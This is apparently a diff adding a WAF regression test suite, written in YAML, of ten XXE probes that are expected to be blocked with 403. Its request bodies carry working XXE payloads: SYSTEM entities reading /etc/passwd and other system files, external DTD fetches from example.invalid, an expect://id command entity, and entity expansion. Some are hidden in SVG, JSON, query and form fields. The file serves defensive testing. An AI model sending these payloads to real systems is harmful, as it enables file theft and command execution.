@@ -1,0 +1,171 @@
+schemaVersion: "1.0.0"
+name: XML External Entity (XXE) Probes
+description: Inert OWASP A05 XXE, DTD entity expansion, parameter entity, and XInclude regression probes using non-destructive signature strings.
+category: xxe
+cases:
+  - id: xxe-doctype-system-passwd
+    name: Classic DOCTYPE SYSTEM file entity probe
+    category: xxe
+    expectedVerdict: blocked
+    expectedStatuses: [403]
+    request:
+      method: POST
+      path: /api/xml
+      contentType: application/xml
+      body: '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><root>&xxe;</root>'
+    variationTarget:
+      location: none
+    variations:
+      enabled: false
+    tags: [owasp-a05, xml, entity]
+    notes: Validates blocking of XML DOCTYPE declarations defining external SYSTEM file entities.
+
+  - id: xxe-parameter-entity-dtd
+    name: External parameter entity DTD probe
+    category: xxe
+    expectedVerdict: blocked
+    expectedStatuses: [403]
+    request:
+      method: POST
+      path: /api/xml
+      contentType: application/xml
+      body: '<!DOCTYPE data [<!ENTITY % dtd SYSTEM "http://example.invalid/evil.dtd">%dtd;]><data/>'
+    variationTarget:
+      location: none
+    variations:
+      enabled: false
+    tags: [owasp-a05, xml, parameter-entity]
+    notes: Validates blocking of external XML parameter entity references in DTD blocks.
+
+  - id: xxe-billion-laughs-nested
+    name: Minimal nested ENTITY expansion (Billion Laughs signature)
+    category: xxe
+    expectedVerdict: blocked
+    expectedStatuses: [403]
+    request:
+      method: POST
+      path: /api/import
+      contentType: text/xml
+      body: '<!DOCTYPE lolz [<!ENTITY lol "lol"><!ENTITY lol2 "&lol;&lol;">]><lolz>&lol2;</lolz>'
+    variationTarget:
+      location: none
+    variations:
+      enabled: false
+    tags: [owasp-a05, xml, dos-signature]
+    notes: Validates blocking of recursive/nested XML entity definitions indicative of expansion attacks.
+
+  - id: xxe-xinclude-file
+    name: XInclude xi:include local file probe
+    category: xxe
+    expectedVerdict: blocked
+    expectedStatuses: [403]
+    request:
+      method: POST
+      path: /api/soap
+      contentType: application/xml
+      body: '<foo xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include parse="text" href="file:///etc/hosts"/></foo>'
+    variationTarget:
+      location: none
+    variations:
+      enabled: false
+    tags: [owasp-a05, xml, xinclude]
+    notes: Validates blocking of XInclude tags referencing external local resources.
+
+  - id: xxe-expect-wrapper
+    name: PHP expect:// external entity probe
+    category: xxe
+    expectedVerdict: blocked
+    expectedStatuses: [403]
+    request:
+      method: POST
+      path: /api/xml
+      contentType: application/xml
+      body: '<!DOCTYPE r [<!ENTITY x SYSTEM "expect://id">]><r>&x;</r>'
+    variationTarget:
+      location: none
+    variations:
+      enabled: false
+    tags: [owasp-a05, xml, expect-wrapper]
+    notes: Validates blocking of expect:// stream wrappers inside XML external entities.
+
+  - id: xxe-public-dtd-identifier
+    name: DOCTYPE PUBLIC external DTD identifier
+    category: xxe
+    expectedVerdict: blocked
+    expectedStatuses: [403]
+    request:
+      method: POST
+      path: /api/xml
+      contentType: application/xml
+      body: '<!DOCTYPE foo PUBLIC "-//Example//DTD Test//EN" "http://example.invalid/ext.dtd"><foo/>'
+    variationTarget:
+      location: none
+    variations:
+      enabled: false
+    tags: [owasp-a05, xml, dtd]
+    notes: Validates blocking of external PUBLIC DTD URI declarations.
+
+  - id: xxe-svg-xml-entity
+    name: Inline SVG upload carrying XXE entity
+    category: xxe
+    expectedVerdict: blocked
+    expectedStatuses: [403]
+    request:
+      method: POST
+      path: /api/upload/svg
+      contentType: image/svg+xml
+      body: '<!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///etc/hostname">]><svg>&xxe;</svg>'
+    variationTarget:
+      location: none
+    variations:
+      enabled: false
+    tags: [owasp-a05, svg, entity]
+    notes: Validates WAF inspects SVG XML bodies for external entity declarations.
+
+  - id: xxe-json-nested-xml-payload
+    name: XXE DOCTYPE embedded inside nested JSON field
+    category: xxe
+    expectedVerdict: blocked
+    expectedStatuses: [403]
+    request:
+      method: POST
+      path: /api/transform
+      contentType: application/json
+      body: '{"input":{"xml":"<!DOCTYPE x [<!ENTITY a SYSTEM \"file:///etc/passwd\">]><x>&a;</x>"}}'
+    variationTarget:
+      location: json-field
+      key: input.xml
+    tags: [owasp-a05, body, json, nested]
+    notes: Validates detection of XML external entity probes carried inside nested JSON strings.
+
+  - id: xxe-query-param-doctype
+    name: XXE DOCTYPE signature inside query parameter
+    category: xxe
+    expectedVerdict: blocked
+    expectedStatuses: [403]
+    request:
+      method: GET
+      path: /api/parse
+      query:
+        doc: '<!DOCTYPE a [<!ENTITY e SYSTEM "file:///etc/passwd">]>'
+    variationTarget:
+      location: query
+      key: doc
+    tags: [owasp-a05, query, entity]
+    notes: Validates detection of DTD entity declarations passed via query parameters.
+
+  - id: xxe-form-field-entity
+    name: XXE ENTITY declaration in form POST body
+    category: xxe
+    expectedVerdict: blocked
+    expectedStatuses: [403]
+    request:
+      method: POST
+      path: /api/preview
+      contentType: application/x-www-form-urlencoded
+      body: "xml=%3C!DOCTYPE%20x%20%5B%3C!ENTITY%20y%20SYSTEM%20%22http%3A%2F%2Fexample.invalid%2Fx%22%3E%5D%3E"
+    variationTarget:
+      location: form-field
+      key: xml
+    tags: [owasp-a05, body, form, entity]
+    notes: Validates URL-encoded form body inspection catches XXE entity definitions.
